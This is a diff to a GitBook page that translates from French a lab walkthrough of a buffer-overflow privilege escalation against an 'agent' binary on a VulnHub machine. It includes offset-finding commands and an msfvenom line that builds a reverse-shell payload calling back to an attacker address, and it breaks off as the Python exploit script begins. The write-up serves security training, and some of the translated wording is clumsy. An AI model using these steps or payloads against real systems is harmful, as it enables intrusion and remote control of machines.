@@ -1,11 +1,14 @@
 ---
+description: >-
+  Offensive security notes for Agent Binary, with practical commands,
+  exploitation workflow, validation steps, and pentesting context.
 icon: file-code
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -20,54 +23,54 @@ layout:
     visible: true
 ---
 
-# Binaire agent
+# Agent Binary
 
 {% hint style="info" %}
-Le Buffer Overflow suivant résulte d'une élévation de privilèges sur une machine VulnHub. Le binaire vulnérable est un exécutable appelé "agent" sur un système Linux. Voici la procédure complète sur la manière d'exploiter le débordement de tampon :
+The following Buffer Overflow results from a privilege escalation on a VulnHub machine. The vulnerable bin is an executable called "agent" on a Linux system. Here is the complete procedure on how to exploit the buffer release:
 {% endhint %}
 
-## Exploitation du dépassement de tampon :
+## Exploitation of buffer overflow:
 
-**Identification du Binaire "agent":**
+**Identification of the “agent” Binary:**
 
-* Utilisation de la commande `find` pour localiser le binaire nommé "agent" sur la machine cible.
-* Le binaire de 32 bits est trouvé avec un fichier texte indiquant son exécution par le root sur le port 7788.
+* Use the `find` command to locate the bin named "agent" on the machine.
+* The 32-bit binary is found with a text file indicating its execution by root on port 7788.
 
 <figure><img src="../../../.gitbook/assets/image (1874).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1878).png" alt=""><figcaption></figcaption></figure>
 
-**Transfert du Binaire avec Netcat:**
+**Binary transfer with Netcat:**
 
-Utilisation de Netcat pour transférer le binaire de la machine cible vers l'équipement de l'attaquant.
+Using Netcat to transfer the binary of the machine to the attaquant equipment.
 
 <figure><img src="../../../.gitbook/assets/image (1875).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse du Code avec** [ghidra ](https://ghidra-sre.org/)**:**
+**Code analysis with** [ghidra ](https://ghidra-sre.org/)**:**
 
-* Utilisation du logiciel Ghidra pour analyser le code source du binaire.
+* Use of Ghidra software to analyze the binary source code.
 
 <figure><img src="../../../.gitbook/assets/image (1876).png" alt=""><figcaption></figcaption></figure>
 
-* Identification de la variable "validcode" contenant le code ID en hexadécimal.
+* Identification of the variable "validcode" containing the code ID in hexadecimal.
 
 <figure><img src="../../../.gitbook/assets/image (1877).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1879).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse du Buffer Overflow:**
+**Buffer Overflow Analysis:**
 
-Dans la fonction "report()", repérage d'une vulnérabilité de buffer overflow utilisant la fonction "gets".
+Using the "report()" function, detect a buffer overflow vulnerability using the "gets" function.
 
 <figure><img src="../../../.gitbook/assets/image (1880).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1881).png" alt=""><figcaption></figcaption></figure>
 
-**Exploitation du Buffer Overflow avec GDB:**
+**Exploitation of Buffer Overflow with GDB:**
 
 <figure><img src="../../../.gitbook/assets/image (1819).png" alt=""><figcaption></figcaption></figure>
 
-* Création d'une chaîne de 200 caractères "A" pour tester le débordement.
+* Created a 200 character string "A" to test for overflow.
 
 ```python
 python -c 'print("A"*200)'
@@ -75,17 +78,17 @@ python -c 'print("A"*200)'
 
 <figure><img src="../../../.gitbook/assets/image (1820).png" alt=""><figcaption></figcaption></figure>
 
-Observation du remplacement de l'EIP (Instruction Pointer) avec la commande "pattern create 200".
+Note the replacement of the EIP (Instruction Pointer) with the command "pattern create 200".
 
 <figure><img src="../../../.gitbook/assets/image (1821).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1822).png" alt=""><figcaption></figcaption></figure>
 
-* Identification de l'offset avec la commande "pattern offset $eip".
+* Identification of the offset with the command "pattern offset $eip".
 
 <figure><img src="../../../.gitbook/assets/image (1823).png" alt=""><figcaption></figcaption></figure>
 
-* Verification avec une insertion d'une chaine EIP de 168 A + 4 caractères B:
+* Verification with an insertion of an EIP string of 168 A + 4 B characters:
 
 ```python
 python -c 'print("A"*168 + "B"*4)'
@@ -93,13 +96,13 @@ python -c 'print("A"*168 + "B"*4)'
 
 <figure><img src="../../../.gitbook/assets/image (1824).png" alt=""><figcaption></figcaption></figure>
 
-* Validation des protections avec la commande "checksec".
+* Validation of protections with the "checksec" command.
 
 <figure><img src="../../../.gitbook/assets/image (1825).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de l'ASLR:**
+**ASLR Verification:**
 
-Recherche des adresses statiques du binaire avec la commande "objdump -d agent | grep -i 'FF D0'".
+Search for static addresses of the binary with the command "objdump -d agent | grep -i 'FF D0'".
 
 ```bash
 objdump -d agent | grep -i "FF D0"
@@ -107,9 +110,9 @@ objdump -d agent | grep -i "FF D0"
 
 <figure><img src="../../../.gitbook/assets/image (1831).png" alt=""><figcaption></figcaption></figure>
 
-**Création du Shellcode pour la Reverse Shell:**
+**Creation of Shellcode for the Reverse Shell:**
 
-Utilisation de Metasploit pour générer un shellcode pour une reverse shell.
+Using Metasploit to generate shellcode for a reverse shell.
 
 ```bash
 msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.71.128 LPORT=443 -b '\x00\x0a\x0d' -f c
@@ -117,8 +120,8 @@ msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.71.128 LPORT=443 -b '\x00\
 
 <figure><img src="../../../.gitbook/assets/image (1830).png" alt=""><figcaption></figcaption></figure>
 
-**Script Python pour l'Exploitation:**\
-Écriture d'un script Python pour se connecter au service vulnérable et exploiter le buffer overflow.
+**Python Script for Operation:**\
+Writing a Python script to connect to the vulnerable service and exploit the buffer overflow.
 
 ```python
 #!/usr/bin/python3 
